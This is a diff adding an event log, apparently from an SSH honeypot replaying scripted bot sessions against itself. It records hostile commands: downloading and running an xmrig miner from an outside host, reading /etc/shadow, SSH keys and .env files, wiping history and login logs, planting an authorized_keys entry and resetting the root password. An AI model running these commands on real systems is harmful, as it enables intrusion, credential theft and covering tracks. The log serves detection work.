@@ -1,0 +1,61 @@
+{"t": 1798414207.353, "ev": "open", "version": "0.1.0"}
+{"t": 1798414207.373, "ev": "knock", "id": "74c87921f6", "ip": "127.0.0.1", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798414207.376, "ev": "login", "id": "74c87921f6", "ip": "127.0.0.1", "user": "root", "password": "123456", "ok": false}
+{"t": 1798414209.256, "ev": "close", "id": "74c87921f6", "ip": "127.0.0.1", "seconds": 1.9, "commands": 0, "why": "ConnectionLost"}
+{"t": 1798414209.354, "ev": "knock", "id": "72388dae5e", "ip": "127.0.0.1", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798414209.36, "ev": "login", "id": "72388dae5e", "ip": "127.0.0.1", "user": "root", "password": "123456", "ok": false}
+{"t": 1798414211.553, "ev": "close", "id": "72388dae5e", "ip": "127.0.0.1", "seconds": 2.3, "commands": 0, "why": "ConnectionLost"}
+{"t": 1798414211.559, "ev": "knock", "id": "f1f5908123", "ip": "127.0.0.1", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798414211.562, "ev": "login", "id": "f1f5908123", "ip": "127.0.0.1", "user": "root", "password": "123456", "ok": true}
+{"t": 1798414211.568, "ev": "close", "id": "f1f5908123", "ip": "127.0.0.1", "seconds": 0.0, "commands": 0, "why": ""}
+{"t": 1798414211.575, "ev": "knock", "id": "fdf319eab4", "ip": "127.0.0.1", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798414211.658, "ev": "login", "id": "fdf319eab4", "ip": "127.0.0.1", "user": "root", "password": "123456", "ok": true}
+{"t": 1798414211.664, "ev": "command", "id": "fdf319eab4", "ip": "127.0.0.1", "text": "uname -s -v -n -r -m", "n": 1}
+{"t": 1798414212.375, "ev": "close", "id": "fdf319eab4", "ip": "127.0.0.1", "seconds": 0.8, "commands": 1, "why": ""}
+{"t": 1798414212.452, "ev": "knock", "id": "8b3a733f28", "ip": "127.0.0.1", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798414212.455, "ev": "login", "id": "8b3a733f28", "ip": "127.0.0.1", "user": "root", "password": "123456", "ok": true}
+{"t": 1798414212.458, "ev": "command", "id": "8b3a733f28", "ip": "127.0.0.1", "text": "ps aux | grep -v grep | grep kdevtmpfsi", "n": 1}
+{"t": 1798414213.166, "ev": "command", "id": "8b3a733f28", "ip": "127.0.0.1", "text": "pkill -9 kdevtmpfsi; rm -rf /tmp/.x", "n": 2}
+{"t": 1798414213.167, "ev": "rival", "id": "8b3a733f28", "ip": "127.0.0.1", "how": "pkill -9 kdevtmpfsi"}
+{"t": 1798414213.167, "ev": "delete", "id": "8b3a733f28", "ip": "127.0.0.1", "path": "/tmp/.x"}
+{"t": 1798414213.873, "ev": "command", "id": "8b3a733f28", "ip": "127.0.0.1", "text": "cd /tmp; wget -q http://203.0.113.8/xmrig -O .m; chmod +x .m; ./.m -o stratum+tcp://198.51.100.7:3333", "n": 3}
+{"t": 1798414213.874, "ev": "url", "id": "8b3a733f28", "ip": "127.0.0.1", "url": "http://203.0.113.8/xmrig", "tool": "wget"}
+{"t": 1798414213.874, "ev": "run", "id": "8b3a733f28", "ip": "127.0.0.1", "path": "/tmp/.m", "kind": "program"}
+{"t": 1798414215.985, "ev": "close", "id": "8b3a733f28", "ip": "127.0.0.1", "seconds": 3.6, "commands": 3, "why": ""}
+{"t": 1798414216.059, "ev": "knock", "id": "90b59d484c", "ip": "127.0.0.1", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798414216.062, "ev": "login", "id": "90b59d484c", "ip": "127.0.0.1", "user": "root", "password": "123456", "ok": true}
+{"t": 1798414216.065, "ev": "command", "id": "90b59d484c", "ip": "127.0.0.1", "text": "cat /root/.bash_history", "n": 1}
+{"t": 1798414216.066, "ev": "bait", "id": "90b59d484c", "ip": "127.0.0.1", "path": "/root/.bash_history"}
+{"t": 1798414216.774, "ev": "command", "id": "90b59d484c", "ip": "127.0.0.1", "text": "cat /etc/shadow", "n": 2}
+{"t": 1798414217.559, "ev": "command", "id": "90b59d484c", "ip": "127.0.0.1", "text": "ls -la /root/.ssh /home/*/.ssh", "n": 3}
+{"t": 1798414218.265, "ev": "command", "id": "90b59d484c", "ip": "127.0.0.1", "text": "cat /opt/borealine/.env", "n": 4}
+{"t": 1798414218.265, "ev": "bait", "id": "90b59d484c", "ip": "127.0.0.1", "path": "/opt/borealine/.env"}
+{"t": 1798414218.972, "ev": "command", "id": "90b59d484c", "ip": "127.0.0.1", "text": "find / -name '*.env' -type f", "n": 5}
+{"t": 1798414219.681, "ev": "close", "id": "90b59d484c", "ip": "127.0.0.1", "seconds": 3.7, "commands": 5, "why": ""}
+{"t": 1798414219.686, "ev": "knock", "id": "3c62e1b3cf", "ip": "127.0.0.1", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798414219.691, "ev": "login", "id": "3c62e1b3cf", "ip": "127.0.0.1", "user": "root", "password": "123456", "ok": true}
+{"t": 1798414219.693, "ev": "command", "id": "3c62e1b3cf", "ip": "127.0.0.1", "text": "uname -a", "n": 1}
+{"t": 1798414220.399, "ev": "command", "id": "3c62e1b3cf", "ip": "127.0.0.1", "text": "unset HISTFILE; history -c; rm -rf /var/log/wtmp /var/log/btmp /root/.bash_history", "n": 2}
+{"t": 1798414220.4, "ev": "hide", "id": "3c62e1b3cf", "ip": "127.0.0.1", "how": "unset HISTFILE"}
+{"t": 1798414220.4, "ev": "hide", "id": "3c62e1b3cf", "ip": "127.0.0.1", "how": "history -c"}
+{"t": 1798414220.4, "ev": "delete", "id": "3c62e1b3cf", "ip": "127.0.0.1", "path": "/var/log/wtmp"}
+{"t": 1798414220.4, "ev": "delete", "id": "3c62e1b3cf", "ip": "127.0.0.1", "path": "/var/log/btmp"}
+{"t": 1798414220.4, "ev": "delete", "id": "3c62e1b3cf", "ip": "127.0.0.1", "path": "/root/.bash_history"}
+{"t": 1798414221.105, "ev": "command", "id": "3c62e1b3cf", "ip": "127.0.0.1", "text": "ls /var/log", "n": 3}
+{"t": 1798414221.811, "ev": "close", "id": "3c62e1b3cf", "ip": "127.0.0.1", "seconds": 2.1, "commands": 3, "why": ""}
+{"t": 1798414221.816, "ev": "knock", "id": "64b67d5d38", "ip": "127.0.0.1", "client": "SSH-2.0-AsyncSSH_2.25.0", "hassh": "1ad792c147a8e901fde5b196a3f702ec"}
+{"t": 1798414221.818, "ev": "login", "id": "64b67d5d38", "ip": "127.0.0.1", "user": "root", "password": "123456", "ok": true}
+{"t": 1798414221.821, "ev": "command", "id": "64b67d5d38", "ip": "127.0.0.1", "text": "cd ~; chattr -ia .ssh; lockr -ia .ssh", "n": 1}
+{"t": 1798414221.822, "ev": "unknown", "id": "64b67d5d38", "ip": "127.0.0.1", "name": "lockr"}
+{"t": 1798414222.528, "ev": "command", "id": "64b67d5d38", "ip": "127.0.0.1", "text": "cd ~ && rm -rf .ssh && mkdir .ssh && echo \"ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDtestonlyROOM2211 bot@example\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~", "n": 2}
+{"t": 1798414222.528, "ev": "delete", "id": "64b67d5d38", "ip": "127.0.0.1", "path": "/root/.ssh"}
+{"t": 1798414222.529, "ev": "write", "id": "64b67d5d38", "ip": "127.0.0.1", "path": "/root/.ssh/authorized_keys", "text": "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQDtestonlyROOM2211 bot@example\n", "size": 68}
+{"t": 1798414222.529, "ev": "key", "id": "64b67d5d38", "ip": "127.0.0.1", "kind": "ssh-rsa", "print": "7cf07b7d4ea8b22fb34de13e96e2e047", "note": "bot@example"}
+{"t": 1798414223.235, "ev": "command", "id": "64b67d5d38", "ip": "127.0.0.1", "text": "cat /proc/cpuinfo | grep name | wc -l", "n": 3}
+{"t": 1798414226.944, "ev": "command", "id": "64b67d5d38", "ip": "127.0.0.1", "text": "echo \"root:Pw11abcdefg\"|chpasswd|bash", "n": 4}
+{"t": 1798414226.945, "ev": "password", "id": "64b67d5d38", "ip": "127.0.0.1", "user": "root", "new": "Pw11abcdefg"}
+{"t": 1798414227.65, "ev": "command", "id": "64b67d5d38", "ip": "127.0.0.1", "text": "free -m | grep Mem | awk '{print $2 ,$3, $4, $5, $6, $7}'", "n": 5}
+{"t": 1798414228.359, "ev": "command", "id": "64b67d5d38", "ip": "127.0.0.1", "text": "crontab -l", "n": 6}
+{"t": 1798414229.068, "ev": "command", "id": "64b67d5d38", "ip": "127.0.0.1", "text": "w", "n": 7}
+{"t": 1798414229.862, "ev": "command", "id": "64b67d5d38", "ip": "127.0.0.1", "text": "uname -m", "n": 8}
+{"t": 1798414230.568, "ev": "close", "id": "64b67d5d38", "ip": "127.0.0.1", "seconds": 8.8, "commands": 8, "why": ""}
